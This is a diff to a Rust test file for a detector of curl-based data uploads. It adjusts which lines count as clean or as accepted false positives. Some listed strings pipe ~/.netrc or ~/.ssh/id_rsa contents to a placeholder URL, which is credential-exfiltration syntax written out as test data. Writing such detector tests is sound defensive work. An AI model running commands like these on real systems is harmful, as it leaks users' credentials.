@@ -91,6 +91,9 @@ fn the_reviewers_additions_are_flagged() {
 fn documentation_negatives_stay_clean_and_accepted_false_positives_are_listed() {
     for line in [
         "cat payload.json | curl -d @- URL",
+        "echo \"see ~/.netrc\" | curl -d @- URL",
+        "printf '%s' ~/.ssh/id_rsa | curl -d @- URL",
+        "printf %s env | curl -d @- URL",
         "jq . data.json | curl -d @- URL",
         "openssl rand -hex 16 | curl -d @- URL",
         "curl -d \"$(date)\" URL",
@@ -106,8 +109,10 @@ fn documentation_negatives_stay_clean_and_accepted_false_positives_are_listed() 
     // The accepted false positives (safe side): a producer or a substitution
     // that only mentions a credential file or the word env as an argument.
     for line in [
-        "echo \"see ~/.netrc\" | curl -d @- URL",
         "sudo echo cat ~/.netrc | curl -d @- URL",
+        "echo \"$(cat ~/.netrc)\" | curl -d @- URL",
+        "echo ~/.netrc; cat ~/.netrc | curl -d @- URL",
+        "echo x | sudo echo ~/.netrc | curl -d @- URL",
         "curl -d \"$(which env)\" URL",
         "curl -d \"$(catalog ~/.netrc)\" URL",
     ] {
